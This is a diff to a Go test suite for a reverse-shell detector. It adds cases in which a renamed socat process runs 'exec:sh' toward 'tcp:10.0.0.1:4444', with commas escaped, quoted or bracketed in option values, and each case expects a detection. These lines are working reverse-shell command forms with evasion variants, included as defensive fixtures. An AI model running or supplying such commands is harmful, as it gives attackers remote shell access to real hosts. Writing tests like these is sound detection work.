@@ -441,6 +441,11 @@ func TestDetectReverseShells(t *testing.T) {
 		// A socat option value may carry spaces; only the address part, up to the
 		// first comma, must be one word (socat refuses whitespace in it).
 		{name: "renamed socat with an option value carrying a space", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y")}, wantCount: 1},
+		// socat reads a comma nested at \x, in quotes or in a bracket group as
+		// part of the option value, so the address is still one argv word.
+		{name: "renamed socat with an escaped comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", `tcp:10.0.0.1:4444,setsockopt-string=1:7:x\, y`)}, wantCount: 1},
+		{name: "renamed socat with a quoted comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", `tcp:10.0.0.1:4444,setsockopt-string=1:7:"x, y"`)}, wantCount: 1},
+		{name: "renamed socat with a bracketed comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444,setsockopt-string=1:7:(x, y)")}, wantCount: 1},
 		{name: "renamed socat with a spaced option value and the address first", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y", "exec:sh")}, wantCount: 1},
 	}
 
